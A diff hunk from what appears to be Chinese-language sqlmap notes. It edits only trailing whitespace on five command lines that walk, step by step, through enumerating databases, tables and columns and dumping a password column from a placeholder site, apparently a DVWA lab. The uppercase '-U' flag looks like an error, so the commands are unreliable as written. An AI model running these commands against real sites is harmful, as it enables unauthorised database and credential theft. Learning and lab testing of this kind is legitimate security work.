@@ -9,8 +9,8 @@
 -C  指定列名
 --dump 获取指定了前面全部名的数据
 
-Python sqlmap.py -U http://www.test.com/index.jsp?id=1
-Python sqlmap.py -U http://www.tets.com/index.jsp?id=1 --dbs
-Python sqlmap.py -U http://www.test.com/index.jsp?id=1 -D dvaw --tables
-Python sqlmap.py -U http://www.test.com/index.jsp?id=1 -D dvaw -T user --columns
-Python sqlmap.py -U http://www.test.com/index.jsp?id=1 -D dvaw -T user -C password --dump
+Python sqlmap.py -U http://www.test.com/index.jsp?id=1  
+Python sqlmap.py -U http://www.tets.com/index.jsp?id=1 --dbs  
+Python sqlmap.py -U http://www.test.com/index.jsp?id=1 -D dvaw --tables  
+Python sqlmap.py -U http://www.test.com/index.jsp?id=1 -D dvaw -T user --columns  
+Python sqlmap.py -U http://www.test.com/index.jsp?id=1 -D dvaw -T user -C password --dump  
